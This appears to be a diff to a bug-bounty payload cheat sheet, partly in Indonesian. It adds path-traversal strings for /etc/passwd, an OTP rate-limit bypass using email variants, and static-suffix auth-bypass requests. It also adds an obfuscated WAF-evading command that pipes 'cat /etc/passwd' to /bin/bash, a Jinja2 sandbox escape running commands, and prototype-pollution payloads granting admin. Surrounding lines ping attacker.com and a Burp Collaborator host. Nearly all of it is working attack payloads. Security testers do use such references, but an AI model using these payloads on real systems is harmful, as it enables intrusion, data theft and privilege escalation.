@@ -234,6 +234,9 @@ SeLeCt * FrOm uSeRs                -- case variation
 ..%252f..%252f..%252fetc%252fpasswd   # double URL encoding
 /etc/passwd%00.jpg                     # null byte truncation
 ....\/....\/etc/passwd                 # mix of separators
+/.&./.&./.&./.&./.&./etc/passwd        # dot-ampersand normalization (2026)
+....//....//....//etc/passwd           # double-dot slash collapse
+..;/..;/..;/etc/passwd                 # semicolon matrix
 ```
 
 ---
@@ -303,6 +306,38 @@ GET /oauth2/auth?response_type=code&client_id=X&redirect_uri=Y&scope=Z
 GET /oauth2/auth?response_type=code&client_id=X&redirect_uri=Y&scope=Z
 # Missing/static state parameter = CSRF on OAuth = account linkage attack
 ```
+
+### OTP / Email Normalization (rate-limit bypass, 2026)
+```text
+victim(1)@example.com      # () comment, ignored by lookup
+victim(x9)@example.com     # () comment, ignored
+victim+1@example.com       # plus tag, ignored
+v.i.c.t.i.m@example.com    # dots, ignored (Gmail)
+VICTIM@example.com         # case, ignored
+```
+Rate limiter counts the raw string; lookup normalizes to the same account.
+Each variant can give a fresh quota. Bounded — prove separate counter, not
+mass brute-force. Detail: `hunt-parser-bypass` §4.
+
+### Static-Extension & Dot-Segment Bypass (2026)
+
+```http
+# Control — protected
+GET /UserInfo.aspx?refID=1        → 401
+
+# Bypass — static suffix
+GET /UserInfo.aspx?refID=1/.css   → 200 + mass PII
+GET /UserInfo.aspx?refID=1/.js    → 200
+GET /UserInfo.aspx?refID=1;.css   → 200
+GET /UserInfo.aspx?refID=1%2e.css → 200
+
+# Dot-segment traversal
+GET /.&./.&./.&./etc/passwd       → 200
+GET /../../../../etc/passwd       → 400 (control)
+```
+
+Verdict: `200 + data` berbeda baseline = HIT; `200` error/login = status-code
+bug; `401→404/405` = peta. Detail: `hunt-parser-bypass` §1–2.
 
 ### Path Case & Double-Slash Auth-Bypass (filter vs router disagreement — pola `mdm.zoho.com`)
 
@@ -457,6 +492,11 @@ $(nslookup attacker.burpcollaborator.net)
 & dir
 | type C:\Windows\win.ini
 & ping -n 1 attacker.com
+
+# WAF obfuscation — backslash + $IFS + hex + wildcard (2026)
+e\c\h\o$IFS-e$IFS'\x63\x61\x74\x20\x2F\x65\x74\x63\x2F\x70\x61\x73\x73\x77\x64'|/???/\b**\h
+# → echo -e 'cat /etc/passwd' | /bin/bash
+# Variants: c'a't, c\at, /???/c?t, ${IFS}, $'\x20', {cat,/etc/passwd}
 ```
 
 ### Context-Specific (filename injection)
@@ -475,13 +515,13 @@ test`id`.jpg
 
 ### Universal Probe (send all, observe which evaluate)
 ```
+${{<%[%'"}}%\   ← polyglot (parser error/eval)
 {{7*7}}        → 49 = Jinja2 (Python) or Twig (PHP)
-${7*7}         → 49 = Freemarker (Java) or Spring EL
+{{7*'7'}}      → 7777777 = Jinja2 (not Twig); 49 = Twig (numeric coercion)
+${7*7}         → 49 = Freemarker / Velocity / Thymeleaf / Smarty / Mako
 <%= 7*7 %>     → 49 = ERB (Ruby) or EJS (Node.js)
-#{7*7}         → 49 = Mako (Python) or Pebble (Java)
+#{7*7}         → 49 = Mako / Ruby Slim / Pug
 *{7*7}         → 49 = Spring Thymeleaf
-{{7*'7'}}      → 7777777 = Jinja2 (not Twig — Twig gives 49)
-${"freemarker.template.utility.Execute"?new()("id")}  → Freemarker RCE
 ```
 
 ### RCE Payloads by Engine
@@ -523,12 +563,47 @@ __${T(java.lang.Runtime).getRuntime().exec("id")}__::.x
 <%= process.mainModule.require('child_process').execSync('id') %>
 ```
 
+### Jinja2 Sandbox / WAF Bypass (2026)
+```jinja
+{{cycler|attr('\x5f\x5finit\x5f\x5f')|attr('\x5f\x5fglobals\x5f\x5f')['os']['popen']('id')|attr('read')()}}
+```
+Atau pindahkan string terlarang ke query param:
+`?c=__init__` + `{{cycler|attr(request.args.c)}}` → 200 OK `uid=33(www-data)`.
+Teknik lain: `|attr`, hex/unicode escapes, string concat, `lipsum.__globals__`,
+`cycler`, `joiner`, `namespace`, `request`. Detail: `hunt-ssti`.
+
 ### Where to Test
 ```
 Name/bio/username fields, email subject templates, invoice/PDF generators,
 URL path parameters reflected in page, error messages, search query reflections,
 HTTP headers that appear in rendered responses, notification templates
 ```
+
+---
+
+## PROTOTYPE POLLUTION PAYLOADS
+
+### Server-side polyglot (2026, @BRuteLogic)
+```json
+{"__proto__":{"path":"/brutepp","brutepp":"brutepp","isAdmin":true,"role":"admin"},"constructor":{"prototype":{"path":"/brutepp","brutepp":"brutepp","isAdmin":true,"role":"admin"}}}
+```
+
+### Cara konfirmasi (zero false positive)
+- `path` → pollutes cookie `Path`; `Set-Cookie: ...; Path=/brutepp` = bukti kuat.
+- `brutepp` → junk key muncul di response/`for..in`/render = confirmed.
+- `__proto__` + `constructor.prototype` → dua jalur tulis; filter biasanya
+  hanya memblokir satu.
+- `isAdmin`/`role` → endpoint gated flip dari public ke admin.
+- `sessions[token]` → prototype lookup bisa memalsukan session.
+
+### Varian
+```text
+?__proto__[isAdmin]=true
+?constructor[prototype][role]=admin
+application/x-www-form-urlencoded dengan key yang sama
+```
+Root: `merge(config, req.body)` deep-merge; CVE-2019-7609 Kibana (CVSS 10).
+Detail: `hunt-parser-bypass` §5, `hunt-nodejs` Phase 2–3.
 
 ---
 
